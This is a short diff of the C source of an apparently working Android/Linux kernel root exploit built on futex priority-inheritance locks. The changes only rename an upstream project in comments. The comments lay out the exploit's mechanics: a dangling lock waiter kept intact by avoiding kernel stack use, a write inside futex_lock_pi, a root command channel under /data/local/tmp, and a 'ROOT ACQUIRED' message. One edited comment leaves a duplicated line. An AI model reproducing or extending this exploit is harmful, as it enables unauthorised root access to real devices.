@@ -846,7 +846,8 @@ static void *w_thr(void *a)
      *
      * markf() does open/write/fsync/close and dangle_drop() does lock_pi_to()
      * (futex syscall).  Each syscall pushes kernel stack frames deeper than
-     * WAITER_DEPTH (0x328), clobbering the stamped waiter.  gl_umi's w_thr
+     * WAITER_DEPTH (0x328), clobbering the stamped waiter.  The upstream
+     * thyme project's w_thr ends with a bare for(;;) __sync_synchronize()
      * ends with a bare for(;;) __sync_synchronize() for the same reason.
      *
      * W holds Bf+M2 forever and its L waiter is dangling — nothing to clean up.
@@ -973,7 +974,7 @@ static int run_stage(uint64_t pc, uint64_t right)
     mark("go");
     /* H_B blocks in futex_lock_pi(Bf) forever; the rb_erase_cached write
      * happens synchronously inside that call.  W is in a bare spin holding
-     * Bf+M2 forever — no cleanup needed (matches gl_umi).  No stage_cleanup
+     * Bf+M2 forever — no cleanup needed (matches upstream thyme).  No stage_cleanup
      * on the success path: W's kernel stack must stay pristine. */
     ms(300);
     markf("post-go hb_done=%d hb_ret=%d", g_hb_done, g_hb_ret);
@@ -1094,7 +1095,7 @@ int main(int argc, char **argv)
 
         /* Note: no argv[2] exec path here on purpose — execlp() would let
          * any process that wins a PATH race run arbitrary code as root.
-         * The old gl_umi rootd mode dropped a root command channel at
+         * The upstream thyme rootd mode dropped a root command channel at
          * /data/local/tmp/rootcmd.sh instead; see docs/03. */
 
         printf("[+] ROOT ACQUIRED\n");
